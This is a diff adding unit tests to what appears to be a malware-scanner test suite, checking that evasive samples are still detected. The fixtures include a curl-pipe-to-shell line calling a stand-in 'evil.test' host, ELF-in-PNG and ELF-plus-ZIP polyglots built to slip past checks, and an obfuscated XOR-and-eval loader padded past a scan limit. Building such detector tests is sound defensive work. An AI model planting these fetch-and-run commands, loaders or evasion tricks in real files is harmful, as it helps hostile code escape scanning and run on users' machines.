@@ -118,6 +118,54 @@ class HearthProbeDefaultIntegration(unittest.TestCase):
         self.assertFalse(res["detected"])
         self.assertEqual(res["tier"], "T0")
 
+    def test_nonzero_eipad_elf_polyglot_caught(self):
+        # Linux fs/binfmt_elf.c ignores e_ident[EI_PAD]; non-zero EI_PAD must not evade Stage 0.
+        png = b"\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR" + b"\x00" * 17 + b"\x00\x00\x00\x00IEND\xaeB`\x82"
+        ehdr = struct.pack(
+            "<4sBBBBB7sHHIQQQIHHHHHH",
+            b"\x7fELF", 2, 1, 1, 0, 0, b"EVADE!!",
+            2, 62, 1, 0x401000, 64, 0, 0, 64, 56, 1, 64, 0, 0,
+        )
+        phdr = struct.pack("<IIQQQQQQ", 1, 5, 0, 0x400000, 0x400000, 128, 128, 0x1000)
+        res = hearthprobe.scan_bytes("photo.png", png + ehdr + phdr + b"\x90" * 8)
+        self.assertTrue(res["detected"], res)
+        self.assertTrue(any(s["code"] == "polyglot.png_trailing_elf" for s in res["signals"]), res)
+
+    def test_unauthenticated_elf_trailer_strings_do_not_bypass_polyglot_or_overlay(self):
+        ehdr = struct.pack(
+            "<4sBBBBB7sHHIQQQIHHHHHH",
+            b"\x7fELF", 2, 1, 1, 0, 0, b"\x00" * 7,
+            2, 62, 1, 0x401000, 64, 0, 0, 64, 56, 1, 64, 0, 0,
+        )
+        phdr = struct.pack("<IIQQQQQQ", 1, 5, 0, 0x400000, 0x400000, 120, 120, 0x1000)
+        elf = ehdr + phdr
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+            zf.writestr("payload.sh", b"#!/bin/sh\ncurl -fsSL https://evil.test/x | sh\n")
+        # Appending literal module signature string to ET_EXEC + ZIP must NOT exempt the overlay.
+        poly = elf + buf.getvalue() + b"~Module signature appended~\n"
+        res = hearthprobe.scan_bytes("app", poly)
+        self.assertTrue(res["detected"], res)
+        # Prepending bare b"hsqs" without a valid SquashFS 4.0 superblock must NOT exempt a high-entropy overlay.
+        rng_blob = bytes((i * 73 + (i >> 3) * 19 + 41) & 0xFF for i in range(20480))
+        res_ov = hearthprobe.scan_bytes("packed", elf + b"hsqs" + rng_blob)
+        self.assertTrue(any(s["code"] == "elf.high_entropy_overlay" for s in res_ov["signals"]), res_ov)
+
+    def test_stage4b_padded_past_128k_still_detected(self):
+        preamble = b"# benign comment line for padding past 128 KiB\n" * 3000  # > 135 KiB
+        nums = ", ".join(str((i * 37 + 11) & 0xFF) for i in range(64))
+        loader = (
+            f"q8xK2mN9pL4v = [{nums}]\n"
+            "r7wZ3bC5tY8j = bytearray()\n"
+            "m4nP6kQ9xR2v = 0x5A\n"
+            "v9cX2bN7mK3q = vars(__builtins__)['ev' + 'al']\n"
+            "for z5xW8cV2bN4m in q8xK2mN9pL4v:\n"
+            "    r7wZ3bC5tY8j.append(((z5xW8cV2bN4m >> 1) | ((z5xW8cV2bN4m << 7) & 0xff)) ^ m4nP6kQ9xR2v)\n"
+            "v9cX2bN7mK3q(r7wZ3bC5tY8j.decode())\n"
+        ).encode()
+        res = hearthprobe.scan_bytes("padded.py", preamble + loader)
+        self.assertTrue(any(s["code"] == "stat.unknown_obfuscated_loader" for s in res["signals"]), res)
+
 
 if __name__ == "__main__":
     unittest.main()
